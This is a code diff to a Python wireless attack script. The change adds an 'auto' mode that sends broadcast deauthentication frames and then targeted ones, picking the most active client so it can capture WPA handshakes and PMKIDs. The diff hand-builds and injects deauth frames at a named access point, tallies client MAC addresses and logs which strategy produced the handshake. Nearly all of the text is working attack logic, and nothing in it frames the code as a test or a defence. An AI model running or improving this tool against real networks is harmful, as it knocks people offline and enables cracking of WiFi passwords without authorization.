@@ -138,6 +138,8 @@ def finish(reason, detail, lines):
     if detail:
         say(detail)
     say(verdict)
+    if reason is None and pair_via:
+        say("handshake via %s" % pair_via)
     restore()
     sys.exit(0)
 
@@ -269,7 +271,7 @@ else:
 if CLIENT and CLIENT not in clients:
     say("Client %s not heard in preflight" % CLIENT)
 
-effective = MODE if MODE in ("deauth", "passive") else "deauth"
+effective = MODE if MODE in ("deauth", "passive", "auto") else "deauth"
 if sec.get("mfpr") and effective == "deauth":
     say("PMF required — deauth will be ignored, listening passively")
     effective = "passive"
@@ -286,7 +288,9 @@ client_frames = 0
 injection_failed = False
 pair = None
 pair_client = None
-burst_more = effective == "deauth"
+burst_more = effective in ("deauth", "auto")
+client_counts = {}
+pair_via = ""
 sock = None
 seq = 0
 if effective == "deauth":
@@ -299,11 +303,12 @@ if effective == "deauth":
         burst_more = False
 
 
-def send_burst(count):
+def send_burst(count, target=None):
     global seq
     rate = 2 if CHANNEL <= 14 else 12
     rt = bytes([0, 0, 9, 0, 4, 0, 0, 0, rate])
-    dst = bytes.fromhex(CLIENT.replace(":", "")) if CLIENT else W.BCAST
+    chosen = target or CLIENT
+    dst = bytes.fromhex(chosen.replace(":", "")) if chosen else W.BCAST
     ap = bytes.fromhex(BSSID.replace(":", ""))
     for _ in range(count):
         hdr = struct.pack("<HH", 0x00C0, 0) + dst + ap + ap
@@ -335,6 +340,9 @@ def process(fr):
         reconnect += 1
     if CLIENT and CLIENT in macs:
         client_frames += 1
+    for mac in macs:
+        if mac and mac != BSSID and mac not in (W.BCAST, W.ZERO) and not (int(mac[:2], 16) & 1):
+            client_counts[mac] = client_counts.get(mac, 0) + 1
     if fr["type"] == 1 and fr["subtype"] == 13 and macs and macs[0] == BSSID:
         acked = True
     info = fr.get("eapol")
@@ -360,9 +368,23 @@ deadline = start + SECONDS
 for attempt in range(1, ATTEMPTS + 1):
     if time.time() > deadline or pair:
         break
-    if burst_more and sock is not None:
+    strategy = ("unicast %s" % CLIENT) if CLIENT else "broadcast"
+    target = None
+    burst_now = burst_more
+    if effective == "auto":
+        if attempt == 1:
+            strategy, target = "broadcast", None
+        elif attempt == 2:
+            picked = CLIENT or (max(client_counts, key=client_counts.get) if client_counts else "")
+            if picked:
+                strategy, target = "unicast %s" % picked, picked
+            else:
+                strategy, target = "broadcast", None
+        else:
+            strategy, burst_now = "passive", False
+    if burst_now and sock is not None:
         before = tx_packets()
-        send_burst(BURST)
+        send_burst(BURST, target)
         deauth_sent += BURST
         if attempt == 1:
             time.sleep(0.3)
@@ -378,8 +400,8 @@ for attempt in range(1, ATTEMPTS + 1):
                     injection_doubt = True
                     say("Injection check: aireplay-ng did not move tx_packets either (advisory — bursts continue)")
     seen = sorted({m["msg"] for m in msgs})
-    say("attempt %d/%d burst %d · listening · %s" % (
-        attempt, ATTEMPTS, BURST if burst_more else 0,
+    say("attempt %d/%d %s burst %d · listening · %s" % (
+        attempt, ATTEMPTS, strategy, BURST if burst_now else 0,
         (" ".join(seen) + " seen") if seen else "no eapol yet"))
     remaining = max(0.0, deadline - time.time())
     window = min(3.0, remaining) if attempt < ATTEMPTS else remaining
@@ -403,6 +425,8 @@ for attempt in range(1, ATTEMPTS + 1):
         except OSError:
             pass
         time.sleep(0.1)
+    if pair and not pair_via:
+        pair_via = "%s attempt %d" % (strategy, attempt)
     if pair or capped:
         break
     if attempt == 1:
@@ -498,6 +522,7 @@ detail_lines = [
     "eapol: %d  messages: %s" % (eapol_count, seen_msgs),
     "pmkid seen: %s" % ("yes" if pmkid else "no"),
     "reconnect: %d" % reconnect,
+    "pair_via: %s" % (pair_via or "none"),
 ]
 for peer, ms in sorted(per_client.items()):
     detail_lines.append("client %s: %s" % (peer, ",".join(sorted(ms))))
